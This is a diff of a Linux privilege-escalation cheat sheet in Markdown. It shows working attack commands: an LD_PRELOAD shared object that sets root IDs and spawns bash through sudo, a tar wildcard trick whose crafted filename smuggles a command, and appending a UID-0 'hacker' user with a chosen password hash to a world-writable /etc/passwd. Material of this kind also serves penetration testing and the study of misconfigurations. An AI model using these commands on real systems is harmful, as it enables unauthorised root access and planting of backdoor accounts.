@@ -58,7 +58,7 @@ void _init(){ unsetenv("LD_PRELOAD"); setgid(0); setuid(0); system("/bin/bash");
 ```
 ```bash
 gcc -fPIC -shared -nostartfiles -o /tmp/evil.so evil.c
-sudo LD_PRELOAD=/tmp/evil.so <any-allowed-binary>
+sudo LD_PRELOAD=/tmp/evil.so /usr/bin/find   # any binary that sudo -l allows; requires env_keep+=LD_PRELOAD
 ```
 
 ### 1.3 `CVE-2019-14287` — sudo user-ID bypass
@@ -163,8 +163,8 @@ touch -- '--checkpoint-action=exec=sh payload.sh'
 If `/etc/passwd` is world-writable, append a root-equivalent user with a password hash you control:
 
 ```bash
-openssl passwd -1 -salt xyz Password123     # make a hash
-echo 'hacker:<hash>:0:0:root:/root:/bin/bash' >> /etc/passwd
+HASH=$(openssl passwd -6 -salt xyz Password123)    # SHA-512 crypt hash you control (-1 for MD5 on old systems)
+echo "hacker:${HASH}:0:0:root:/root:/bin/bash" >> /etc/passwd
 su hacker        # UID 0
 ```
 
